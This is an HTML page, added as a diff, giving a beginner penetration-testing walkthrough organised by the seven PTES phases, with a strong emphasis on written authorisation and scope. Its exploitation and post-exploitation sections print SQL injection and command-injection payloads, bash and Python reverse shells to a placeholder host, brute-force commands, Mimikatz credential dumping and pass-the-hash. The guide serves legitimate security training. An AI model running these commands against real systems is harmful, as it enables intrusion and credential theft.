@@ -1,0 +1,818 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Penetration Testing Walkthrough — PTES</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --accent: #FF2D55;
+    --bg: #080C10;
+    --surface: #0E1520;
+    --surface2: #141C28;
+    --border: #1A2332;
+    --text: #C8D6E5;
+    --text-muted: #4A5A6E;
+    --text-dim: #3D4F63;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { background: var(--bg); color: var(--text); font-family: 'Inter', sans-serif; font-size: 15px; line-height: 1.7; }
+  
+  /* Header */
+  .doc-header {
+    background: #0B1017;
+    border-bottom: 3px solid var(--accent);
+    padding: 40px 60px 32px;
+    position: relative;
+    overflow: hidden;
+  }
+  .doc-header::before {
+    content: '';
+    position: absolute;
+    top: 0; right: 0;
+    width: 400px; height: 100%;
+    background: radial-gradient(ellipse at right, rgba(0,194,255,0.05) 0%, transparent 70%);
+    pointer-events: none;
+  }
+  .doc-badge {
+    display: inline-block;
+    background: var(--accent)15;
+    border: 1px solid var(--accent)40;
+    color: var(--accent);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    letter-spacing: 0.15em;
+    text-transform: uppercase;
+    padding: 4px 12px;
+    border-radius: 3px;
+    margin-bottom: 14px;
+  }
+  .doc-title {
+    font-family: 'Syne', sans-serif;
+    font-weight: 800;
+    font-size: 32px;
+    color: #fff;
+    letter-spacing: -0.02em;
+    line-height: 1.2;
+    margin-bottom: 10px;
+  }
+  .doc-subtitle {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    color: var(--text-muted);
+    letter-spacing: 0.05em;
+  }
+  
+  /* Layout */
+  .content {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 48px 60px 80px;
+  }
+  
+  /* Typography */
+  h1 { font-family: 'Syne', sans-serif; font-weight: 800; font-size: 28px; color: #fff; margin: 48px 0 16px; padding-bottom: 12px; border-bottom: 2px solid var(--accent)30; letter-spacing: -0.01em; }
+  h1:first-child { margin-top: 0; }
+  h2 { font-family: 'Syne', sans-serif; font-weight: 700; font-size: 20px; color: var(--accent); margin: 40px 0 14px; padding-left: 14px; border-left: 3px solid var(--accent); letter-spacing: 0.01em; }
+  h3 { font-family: 'Syne', sans-serif; font-weight: 700; font-size: 16px; color: #fff; margin: 28px 0 10px; }
+  h4 { font-family: 'JetBrains Mono', monospace; font-size: 12px; font-weight: 700; color: var(--text-muted); text-transform: uppercase; letter-spacing: 0.12em; margin: 20px 0 8px; }
+  p { margin: 10px 0; color: var(--text); }
+  a { color: var(--accent); text-decoration: none; }
+  a:hover { text-decoration: underline; }
+  strong { color: #fff; font-weight: 600; }
+  em { color: #a0b4c8; font-style: italic; }
+  code { font-family: 'JetBrains Mono', monospace; font-size: 12px; background: var(--surface2); color: var(--accent); padding: 2px 6px; border-radius: 3px; border: 1px solid var(--border); }
+  
+  /* Code blocks */
+  pre { background: var(--surface); border: 1px solid var(--border); border-radius: 8px; padding: 20px 24px; margin: 16px 0; overflow-x: auto; position: relative; }
+  pre::before { content: 'TERMINAL'; position: absolute; top: 8px; right: 14px; font-family: 'JetBrains Mono', monospace; font-size: 9px; color: var(--text-dim); letter-spacing: 0.1em; }
+  pre code { background: none; border: none; padding: 0; color: #7EC8A0; font-size: 13px; line-height: 1.6; }
+  
+  /* Lists */
+  ul, ol { margin: 12px 0 12px 20px; }
+  li { margin: 6px 0; padding-left: 4px; }
+  li input[type="checkbox"] { margin-right: 8px; accent-color: var(--accent); }
+  
+  /* Blockquote */
+  blockquote { background: var(--surface); border-left: 3px solid var(--accent); padding: 16px 20px; margin: 16px 0; border-radius: 0 6px 6px 0; }
+  blockquote p { margin: 0; color: #8BA0B8; font-style: italic; }
+  
+  /* HR */
+  hr { border: none; border-top: 1px solid var(--border); margin: 36px 0; }
+  
+  /* Tables */
+  table { width: 100%; border-collapse: collapse; margin: 16px 0; font-size: 13px; }
+  thead { background: var(--surface2); }
+  th { font-family: 'JetBrains Mono', monospace; font-size: 10px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.1em; color: var(--accent); padding: 12px 16px; text-align: left; border-bottom: 2px solid var(--accent)30; }
+  td { padding: 10px 16px; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  tr:hover td { background: var(--surface)50; }
+  
+  /* Print */
+  @media print {
+    body { background: #fff; color: #1a2332; }
+    .doc-header { background: #0a1520; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    pre { background: #f0f4f8; border-color: #ccc; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    pre code { color: #2d6a3f; }
+    table { border: 1px solid #ddd; }
+    td { border-color: #ddd; }
+    blockquote { background: #f5f7fa; border-color: #0a2463; -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    h2 { color: #0a2463; border-color: #0a2463; }
+    a { color: #0a2463; }
+    code { background: #f0f4f8; color: #0a2463; }
+  }
+  
+  /* Footer */
+  .doc-footer {
+    background: #0B1017;
+    border-top: 1px solid var(--border);
+    padding: 20px 60px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    color: var(--text-dim);
+    letter-spacing: 0.08em;
+  }
+  .doc-footer span { color: var(--accent); }
+  
+  /* Print button */
+  .print-btn {
+    position: fixed;
+    top: 20px;
+    right: 20px;
+    background: var(--accent);
+    color: #000;
+    border: none;
+    border-radius: 6px;
+    padding: 10px 20px;
+    font-family: 'Syne', sans-serif;
+    font-weight: 700;
+    font-size: 12px;
+    letter-spacing: 0.05em;
+    cursor: pointer;
+    z-index: 100;
+  }
+  @media print { .print-btn { display: none; } }
+</style>
+</head>
+<body>
+<button class="print-btn" onclick="window.print()">🖨 Print / Save PDF</button>
+
+<div class="doc-header">
+  <div class="doc-badge">Penetration Testing Documentation</div>
+  <div class="doc-title">Penetration Testing Walkthrough — PTES</div>
+  <div class="doc-subtitle">Penetration Testing Execution Standard — Beginner Field Guide</div>
+</div>
+
+<div class="content">
+<h1>🔴 Penetration Testing Walkthrough — PTES</h1>
+<p><strong>Penetration Testing Execution Standard (PTES) — Beginner Field Guide</strong></p>
+
+<blockquote><strong>What is PTES?</strong></blockquote>
+<blockquote>The Penetration Testing Execution Standard is a framework that defines what a real penetration test should consist of. It covers everything from initial communication with a client through to the final report. Use this guide every time you conduct an engagement.</blockquote>
+
+<hr>
+
+<h2>Overview — The 7 Phases of PTES</h2>
+
+<pre><code>Phase 1 → Pre-Engagement
+Phase 2 → Intelligence Gathering (OSINT & Recon)
+Phase 3 → Threat Modelling
+Phase 4 → Vulnerability Analysis
+Phase 5 → Exploitation
+Phase 6 → Post-Exploitation
+Phase 7 → Reporting</code></pre>
+
+<p>Work through each phase in order. Do not skip phases — especially pre-engagement.</p>
+
+<hr>
+
+<h2>PHASE 1 — Pre-Engagement</h2>
+
+<blockquote><strong>Goal:</strong> Establish the legal and operational foundation before any testing begins. This phase protects you and the client.</blockquote>
+
+<hr>
+
+<h3>1.1 Define the Scope</h3>
+
+<p>Before touching a single system, get the scope in writing. This defines exactly what you are and are not allowed to test.</p>
+
+<p><strong>Questions to answer with the client:</strong></p>
+<ul>
+<li>Which IP addresses, domains, or applications are in scope?</li>
+<li>Are there any systems that must not be touched (production databases, payment processors)?</li>
+<li>What time windows are allowed for testing?</li>
+<li>Are social engineering and phishing in scope?</li>
+<li>Is physical access testing in scope?</li>
+<li>Are denial-of-service tests permitted?</li>
+</ul>
+
+<p><strong>Checklist:</strong></p>
+<ul>
+<li><input type="checkbox" > Written scope document signed by both parties</li>
+<li><input type="checkbox" > IP ranges and/or domain names listed explicitly</li>
+<li><input type="checkbox" > Out-of-scope items documented</li>
+<li><input type="checkbox" > Testing hours agreed</li>
+<li><input type="checkbox" > Emergency stop/contact procedure agreed</li>
+</ul>
+
+<hr>
+
+<h3>1.2 Rules of Engagement (RoE)</h3>
+
+<p>The RoE document governs how you conduct the test. It's separate from scope — it's about <em>how</em> you operate.</p>
+
+<p><strong>What to define:</strong></p>
+<ul>
+<li>Who is your point of contact at the client? (Get their mobile number)</li>
+<li>What happens if you find a critical vulnerability mid-test?</li>
+<li>What happens if you accidentally cause an outage?</li>
+<li>Are you permitted to use destructive exploits?</li>
+<li>Can you retain data/credentials found during testing?</li>
+</ul>
+
+<p><strong>Tip for beginners:</strong> Always get a signed authorisation letter you can show to law enforcement if questioned. This is your "get out of jail" document.</p>
+
+<hr>
+
+<h3>1.3 Legal Agreements</h3>
+
+<p><strong>Documents you need before testing:</strong></p>
+<ul>
+<li><strong>Statement of Work (SoW)</strong> — what you're doing and for how much</li>
+<li><strong>Non-Disclosure Agreement (NDA)</strong> — protects client confidentiality</li>
+<li><strong>Authorisation Letter</strong> — explicit written permission to test named systems</li>
+<li><strong>Rules of Engagement document</strong> — operational conduct rules</li>
+</ul>
+
+<p><strong>Never start testing without signed authorisation.</strong> Testing without permission is a criminal offence in most jurisdictions regardless of intent.</p>
+
+<hr>
+
+<h3>1.4 Set Up Your Environment</h3>
+
+<p><strong>Before you begin:</strong></p>
+<ul>
+<li><input type="checkbox" > Kali Linux (or your preferred distro) updated: <code>sudo apt update && sudo apt full-upgrade</code></li>
+<li><input type="checkbox" > VPN connected if testing remotely</li>
+<li><input type="checkbox" > Note-taking tool open (CherryTree, Obsidian, or plain text)</li>
+<li><input type="checkbox" > Screenshot tool ready (Flameshot on Linux: <code>flameshot gui</code>)</li>
+<li><input type="checkbox" > Create a project folder structure:</li>
+</ul>
+
+<pre><code>mkdir -p ~/engagements/[CLIENT]-[DATE]/{recon,scans,exploits,evidence,loot,report}
+cd ~/engagements/[CLIENT]-[DATE]</code></pre>
+
+<ul>
+<li><input type="checkbox" > Start logging everything: <code>script ~/engagements/[CLIENT]-[DATE]/terminal.log</code></li>
+</ul>
+
+<hr>
+
+<h2>PHASE 2 — Intelligence Gathering</h2>
+
+<blockquote><strong>Goal:</strong> Learn as much as possible about the target <em>before</em> actively scanning. Good recon leads to better attacks. Bad recon wastes time.</blockquote>
+
+<hr>
+
+<h3>2.1 Passive Reconnaissance (OSINT)</h3>
+
+<p>Passive recon means gathering information without directly touching the target systems. The target cannot detect this.</p>
+
+<p><strong>Domain & DNS Information:</strong></p>
+<pre><code># WHOIS lookup
+whois target.com
+
+# DNS records
+dig target.com ANY
+dnsx -d target.com -a -aaaa -mx -ns -txt
+
+# Subdomain enumeration (passive)
+subfinder -d target.com -o subdomains.txt
+amass enum -passive -d target.com</code></pre>
+
+<p><strong>What to look for:</strong></p>
+<ul>
+<li>Subdomains (admin.target.com, dev.target.com, vpn.target.com)</li>
+<li>Mail servers (MX records — useful for phishing scope)</li>
+<li>IP addresses and hosting providers</li>
+<li>Technology stack hints from TXT records</li>
+</ul>
+
+<hr>
+
+<p><strong>Google Dorking:</strong></p>
+
+<p>Use Google to find information about the target that's publicly indexed.</p>
+
+<pre><code># Find login pages
+site:target.com inurl:login
+
+# Find exposed files
+site:target.com filetype:pdf OR filetype:xlsx OR filetype:docx
+
+# Find subdomains
+site:*.target.com
+
+# Find error messages that reveal tech stack
+site:target.com "powered by" OR "error" OR "exception"
+
+# Find exposed admin panels
+site:target.com inurl:admin OR inurl:dashboard OR inurl:wp-admin</code></pre>
+
+<hr>
+
+<p><strong>Certificate Transparency:</strong></p>
+<pre><code># Find subdomains via SSL certificates
+curl -s "https://crt.sh/?q=%25.target.com&output=json" | jq '.[].name_value' | sort -u</code></pre>
+
+<hr>
+
+<p><strong>Email Harvesting:</strong></p>
+<pre><code># Find email addresses (useful for phishing engagements)
+theHarvester -d target.com -b google,linkedin,bing -l 500</code></pre>
+
+<p><strong>What to record:</strong></p>
+<ul>
+<li>All discovered subdomains → <code>recon/subdomains.txt</code></li>
+<li>IP addresses → <code>recon/ips.txt</code></li>
+<li>Email addresses → <code>recon/emails.txt</code></li>
+<li>Technology stack notes → <code>recon/tech-stack.md</code></li>
+<li>Interesting URLs → <code>recon/urls.txt</code></li>
+</ul>
+
+<hr>
+
+<h3>2.2 Active Reconnaissance</h3>
+
+<p>Active recon means directly probing the target. They <em>can</em> detect this. Only do this within agreed testing hours.</p>
+
+<p><strong>Host Discovery:</strong></p>
+<pre><code># Discover live hosts in a range
+nmap -sn 192.168.1.0/24 -oN scans/host-discovery.txt
+
+# If ICMP is blocked, try TCP ping
+nmap -sn -PS22,80,443 192.168.1.0/24</code></pre>
+
+<p><strong>Port Scanning:</strong></p>
+<pre><code># Quick scan — top 1000 ports
+nmap -sV -sC -O 192.168.1.10 -oA scans/quick-scan
+
+# Full port scan (all 65535 ports) — run this while doing other work
+nmap -p- --min-rate 5000 192.168.1.10 -oA scans/full-scan
+
+# Targeted scan on found ports
+nmap -p 22,80,443,8080,8443 -sV -sC -A 192.168.1.10 -oA scans/targeted-scan</code></pre>
+
+<p><strong>Web Application Fingerprinting:</strong></p>
+<pre><code># Identify technology stack
+whatweb https://target.com
+wappalyzer (browser extension)
+
+# Check HTTP headers manually
+curl -I https://target.com
+
+# Directory and file enumeration
+gobuster dir -u https://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt,js,asp,aspx -o scans/gobuster.txt
+
+# Virtual host enumeration
+gobuster vhost -u https://target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt</code></pre>
+
+<p><strong>What to record after recon:</strong></p>
+<ul>
+<li>Open ports and services → <code>scans/</code></li>
+<li>Web application tech stack</li>
+<li>Interesting directories and files found</li>
+<li>Login portals discovered</li>
+<li>Version numbers of services</li>
+</ul>
+
+<hr>
+
+<h2>PHASE 3 — Threat Modelling</h2>
+
+<blockquote><strong>Goal:</strong> Think like the attacker. Based on what you've found, decide what attack paths are most likely to succeed and focus your effort there.</blockquote>
+
+<hr>
+
+<h3>3.1 Identify Assets</h3>
+
+<p>List the high-value targets based on your recon:</p>
+<ul>
+<li>User databases</li>
+<li>Admin panels</li>
+<li>Payment systems</li>
+<li>Internal APIs</li>
+<li>File storage</li>
+<li>Active Directory / Domain Controllers</li>
+</ul>
+
+<hr>
+
+<h3>3.2 Identify Attack Vectors</h3>
+
+<p>For each asset, ask: <em>how could an attacker get to this?</em></p>
+
+<p><strong>Common attack paths for beginners to evaluate:</strong></p>
+
+<table>
+<thead><tr><th>Attack Vector</th><th>Where to look</th></tr></thead><tbody>
+</tbody></table>
+<hr>
+
+<h3>3.3 Prioritise Your Attack Plan</h3>
+
+<p>Write down your top 5 attack paths to try, ordered by likelihood of success.</p>
+
+<p><strong>Example priority list:</strong></p>
+<pre><code>1. Try default credentials on the admin panel at admin.target.com
+2. Test the search functionality for SQL injection
+3. Enumerate the /api/ directory for unauthenticated endpoints
+4. Check for known CVEs on Apache Tomcat 9.0.43 (found on port 8080)
+5. Test file upload functionality for unrestricted file upload</code></pre>
+
+<hr>
+
+<h2>PHASE 4 — Vulnerability Analysis</h2>
+
+<blockquote><strong>Goal:</strong> Systematically find vulnerabilities. This is different from exploitation — you're <em>discovering</em> here, not yet <em>attacking</em>.</blockquote>
+
+<hr>
+
+<h3>4.1 Automated Scanning</h3>
+
+<p><strong>Network vulnerability scanning:</strong></p>
+<pre><code># Nessus (if available) or OpenVAS
+# For quick automated scanning use:
+nmap --script vuln 192.168.1.10 -oA scans/vuln-scan
+
+# Nikto for web servers
+nikto -h https://target.com -o scans/nikto.txt</code></pre>
+
+<p><strong>Web application scanning:</strong></p>
+<pre><code># OWASP ZAP (GUI or CLI)
+zap-baseline.py -t https://target.com -r scans/zap-report.html
+
+# WPScan for WordPress sites
+wpscan --url https://target.com --enumerate u,p,t --api-token [YOUR_TOKEN]</code></pre>
+
+<p><strong>Important:</strong> Automated scanners produce false positives. <em>Every finding must be manually verified before it goes in your report.</em></p>
+
+<hr>
+
+<h3>4.2 Manual Vulnerability Testing</h3>
+
+<p><strong>Web Application Checklist:</strong></p>
+<ul>
+<li><input type="checkbox" > SQL Injection — test all input fields, URL parameters, headers</li>
+<li><input type="checkbox" > XSS (Reflected, Stored, DOM) — test search, comments, profile fields</li>
+<li><input type="checkbox" > Authentication — test for default credentials, username enumeration, lockout bypass</li>
+<li><input type="checkbox" > Authorisation — test IDOR (can user A access user B's data?)</li>
+<li><input type="checkbox" > File Upload — test for unrestricted upload, path traversal</li>
+<li><input type="checkbox" > CSRF — check for missing anti-CSRF tokens on state-changing requests</li>
+<li><input type="checkbox" > SSRF — test URL parameters that fetch remote content</li>
+<li><input type="checkbox" > XXE — test XML input fields</li>
+<li><input type="checkbox" > Insecure Direct Object References — change IDs in requests</li>
+<li><input type="checkbox" > Security Headers — check for missing CSP, HSTS, X-Frame-Options</li>
+</ul>
+
+<p><strong>Tools for manual web testing:</strong></p>
+<pre><code>Burp Suite — intercept and modify HTTP requests
+Firefox DevTools — inspect requests, cookies, JavaScript</code></pre>
+
+<hr>
+
+<p><strong>Network / Infrastructure Checklist:</strong></p>
+<ul>
+<li><input type="checkbox" > Default credentials on all services (SSH, FTP, Telnet, web UIs)</li>
+<li><input type="checkbox" > Unpatched services with known CVEs (searchsploit [service] [version])</li>
+<li><input type="checkbox" > SMB vulnerabilities (EternalBlue, null sessions)</li>
+<li><input type="checkbox" > Anonymous FTP / file share access</li>
+<li><input type="checkbox" > SNMP community strings</li>
+<li><input type="checkbox" > SSL/TLS configuration weaknesses</li>
+</ul>
+
+<pre><code># Check for known exploits
+searchsploit apache 2.4.49
+
+# Test SMB
+enum4linux -a 192.168.1.10
+smbclient -L //192.168.1.10 -N
+
+# Check SSL/TLS
+sslscan target.com
+testssl.sh target.com</code></pre>
+
+<hr>
+
+<h3>4.3 Document All Findings</h3>
+
+<p>For every potential vulnerability found, record:</p>
+<pre><code>Title:          [Descriptive name]
+Location:       [URL, IP, port, parameter]
+Evidence:       [Request/response, screenshot filename]
+Severity guess: [Critical/High/Medium/Low/Info]
+Status:         [To verify / Confirmed / False positive]</code></pre>
+
+<hr>
+
+<h2>PHASE 5 — Exploitation</h2>
+
+<blockquote><strong>Goal:</strong> Prove that the vulnerabilities you found are real and exploitable. This is where you demonstrate actual impact.</blockquote>
+
+<p><strong>Important:</strong> Only exploit what is in scope. Always use the least destructive exploit available to prove the point.</p>
+
+<hr>
+
+<h3>5.1 Exploitation Principles for Beginners</h3>
+
+<ol>
+<li><strong>Document everything before you exploit</strong> — screenshot the pre-exploitation state</li>
+<li><strong>Use the minimum payload needed</strong> — don't run <code>rm -rf</code> to prove RCE; create a file instead</li>
+<li><strong>Take notes in real time</strong> — you will forget details if you wait</li>
+<li><strong>Screenshot every step</strong> — before, during, and after exploitation</li>
+<li><strong>Don't clean up evidence</strong> — leave artifacts for the client to verify (unless RoE says otherwise)</li>
+</ol>
+
+<hr>
+
+<h3>5.2 Common Exploitation Techniques</h3>
+
+<p><strong>SQL Injection:</strong></p>
+<pre><code># Manual test
+' OR '1'='1
+' OR 1=1--
+admin'--
+
+# Automated extraction
+sqlmap -u "https://target.com/login" --data="username=test&password=test" --dbs
+sqlmap -u "https://target.com/login" --data="username=test&password=test" -D [dbname] --tables
+sqlmap -u "https://target.com/login" --data="username=test&password=test" -D [dbname] -T [table] --dump</code></pre>
+
+<p><strong>Default Credentials:</strong></p>
+<pre><code># Try common default credentials manually first
+admin:admin, admin:password, admin:123456, root:root, admin:[blank]
+
+# Automated (only if authorised for brute forcing)
+hydra -l admin -P /usr/share/wordlists/rockyou.txt target.com http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials"</code></pre>
+
+<p><strong>Exploiting Known CVEs:</strong></p>
+<pre><code># Find exploit
+searchsploit [software] [version]
+
+# Use Metasploit
+msfconsole
+search [cve or software name]
+use [module number]
+show options
+set RHOSTS 192.168.1.10
+set LHOST [your IP]
+run</code></pre>
+
+<p><strong>Command Injection:</strong></p>
+<pre><code># Test payloads (in web forms, URL parameters)
+; whoami
+| whoami
+&& whoami
+`whoami`
+$(whoami)</code></pre>
+
+<hr>
+
+<h3>5.3 Gaining a Shell</h3>
+
+<p>When exploitation results in code execution, establish a stable shell:</p>
+
+<p><strong>Netcat listener (on your machine):</strong></p>
+<pre><code>nc -lvnp 4444</code></pre>
+
+<p><strong>Reverse shell payloads:</strong></p>
+<pre><code># Bash
+bash -i &gt;& /dev/tcp/YOUR_IP/4444 0&gt;&1
+
+# Python
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_IP",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh"])'
+
+# PowerShell (Windows)
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('YOUR_IP',4444);$stream = $client.GetStream();..."</code></pre>
+
+<p><strong>Upgrade to stable shell:</strong></p>
+<pre><code>python3 -c 'import pty;pty.spawn("/bin/bash")'
+Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm</code></pre>
+
+<hr>
+
+<h2>PHASE 6 — Post-Exploitation</h2>
+
+<blockquote><strong>Goal:</strong> Once you have access, determine the real impact. How far can you go? What can you access? This demonstrates the true business risk.</blockquote>
+
+<hr>
+
+<h3>6.1 Situational Awareness</h3>
+
+<p>Immediately after gaining access, understand where you are:</p>
+
+<pre><code># Who am I?
+whoami && id
+
+# What system is this?
+uname -a
+hostname
+cat /etc/os-release
+
+# What's on the network?
+ip a
+ip route
+cat /etc/hosts
+
+# What processes are running?
+ps aux
+
+# What other users exist?
+cat /etc/passwd</code></pre>
+
+<hr>
+
+<h3>6.2 Privilege Escalation</h3>
+
+<p>Can you escalate from a low-privileged user to root/SYSTEM?</p>
+
+<p><strong>Linux privilege escalation:</strong></p>
+<pre><code># Automated enumeration
+wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+chmod +x linpeas.sh && ./linpeas.sh | tee /tmp/linpeas-output.txt
+
+# Check sudo permissions
+sudo -l
+
+# Check for SUID binaries
+find / -perm -u=s -type f 2&gt;/dev/null
+
+# Check for writable cron jobs
+cat /etc/crontab
+ls -la /etc/cron*
+
+# Check kernel version for known exploits
+uname -r
+searchsploit linux kernel [version]</code></pre>
+
+<p><strong>Windows privilege escalation:</strong></p>
+<pre><code># Automated enumeration
+.\winPEAS.exe | Out-File C:\Temp\winpeas-output.txt
+
+# Check current privileges
+whoami /priv
+whoami /groups
+
+# Check for unquoted service paths, weak service permissions
+sc query
+accesschk.exe -uwcqv "Everyone" *</code></pre>
+
+<hr>
+
+<h3>6.3 Lateral Movement</h3>
+
+<p>Can you move from your compromised host to other systems?</p>
+
+<pre><code># Dump credentials (Mimikatz on Windows — requires SYSTEM or admin)
+mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+
+# Use found credentials to authenticate elsewhere
+crackmapexec smb 192.168.1.0/24 -u administrator -p 'Password123'
+
+# Pass the hash
+crackmapexec smb 192.168.1.10 -u administrator -H [NTLM_HASH]</code></pre>
+
+<hr>
+
+<h3>6.4 Data Identification (Proof of Impact)</h3>
+
+<p>Find sensitive data to prove impact — do <em>not</em> exfiltrate real customer data. Document that it exists.</p>
+
+<pre><code># Find database config files
+find / -name "*.conf" -o -name "*.config" -o -name "*.env" 2&gt;/dev/null | grep -i db
+
+# Search for credentials in files
+grep -r "password" /var/www/ --include="*.php" --include="*.env" 2&gt;/dev/null
+
+# Find SSH keys
+find / -name "id_rsa" 2&gt;/dev/null</code></pre>
+
+<hr>
+
+<h3>6.5 Persistence (If in Scope)</h3>
+
+<p>Demonstrating persistence shows the client what an attacker could maintain access with. Only do this if explicitly agreed in the RoE.</p>
+
+<pre><code># Add a backdoor user (document — don't leave real backdoors)
+# Create cron reverse shell entry
+# Plant a web shell</code></pre>
+
+<hr>
+
+<h3>6.6 Clean Up</h3>
+
+<p>At the end of testing, remove what you placed:</p>
+<ul>
+<li><input type="checkbox" > Remove web shells</li>
+<li><input type="checkbox" > Remove uploaded files</li>
+<li><input type="checkbox" > Delete created user accounts</li>
+<li><input type="checkbox" > Remove tools uploaded to target</li>
+<li><input type="checkbox" > Document everything you changed in your notes</li>
+</ul>
+
+<hr>
+
+<h2>PHASE 7 — Reporting</h2>
+
+<blockquote><strong>Goal:</strong> Translate your technical findings into a professional document that the client can act on. This is the deliverable they paid for.</blockquote>
+
+<hr>
+
+<h3>7.1 Organise Your Evidence</h3>
+
+<p>Before writing:</p>
+<ul>
+<li><input type="checkbox" > All screenshots named descriptively (<code>finding-01-sqli-login-request.png</code>)</li>
+<li><input type="checkbox" > All terminal logs saved</li>
+<li><input type="checkbox" > All Burp Suite findings exported</li>
+<li><input type="checkbox" > CVSS scores calculated for every finding</li>
+<li><input type="checkbox" > Findings categorised by severity</li>
+</ul>
+
+<hr>
+
+<h3>7.2 Writing Your Report</h3>
+
+<p>Use your Pentest Report Tool and follow the Report Field Helper Guide (Guide 1) to fill in every section.</p>
+
+<p><strong>Order of writing:</strong></p>
+<ol>
+<li>Fill in engagement details first (quick)</li>
+<li>Write your findings while the details are fresh</li>
+<li>Write scope and methodology</li>
+<li>Write executive summary last (you now know the full picture)</li>
+</ol>
+
+<hr>
+
+<h3>7.3 Quality Checklist Before Delivery</h3>
+
+<ul>
+<li><input type="checkbox" > No unexplained jargon in executive summary</li>
+<li><input type="checkbox" > Every finding has a PoC or evidence</li>
+<li><input type="checkbox" > Every finding has a remediation recommendation</li>
+<li><input type="checkbox" > CVSS scores are accurate</li>
+<li><input type="checkbox" > Severity ratings are consistent</li>
+<li><input type="checkbox" > No copy-paste errors or [PLACEHOLDER] text left in</li>
+<li><input type="checkbox" > Client name spelled correctly throughout</li>
+<li><input type="checkbox" > Screenshots are legible and annotated</li>
+<li><input type="checkbox" > Report reviewed by a second person if possible</li>
+</ul>
+
+<hr>
+
+<h2>Quick Reference — Tools by Phase</h2>
+
+<table>
+<thead><tr><th>Phase</th><th>Tools</th></tr></thead><tbody>
+</tbody></table>
+<hr>
+
+<h2>Phase Completion Checklist</h2>
+
+<p>Use this at the end of every engagement:</p>
+
+<ul>
+<li><input type="checkbox" > Pre-engagement documents signed</li>
+<li><input type="checkbox" > Recon completed and documented</li>
+<li><input type="checkbox" > Threat model written</li>
+<li><input type="checkbox" > All systems scanned</li>
+<li><input type="checkbox" > All findings manually verified</li>
+<li><input type="checkbox" > Exploitation documented with evidence</li>
+<li><input type="checkbox" > Post-exploitation scope confirmed with client</li>
+<li><input type="checkbox" > All changes to target systems reverted</li>
+<li><input type="checkbox" > Report completed using Report Tool</li>
+<li><input type="checkbox" > Report reviewed before delivery</li>
+<li><input type="checkbox" > Findings delivered within agreed timeframe</li>
+</ul>
+
+<hr>
+
+<p><em>PTES Walkthrough Guide v1.0 — For beginner penetration testers</em></p>
+<p><em>Reference: http://www.pentest-standard.org</em></p>
+
+</div>
+
+<div class="doc-footer">
+  <div>Penetration Testing Walkthrough — PTES</div>
+  <span>v1.0 — 2026</span>
+</div>
+
+</body>
+</html>
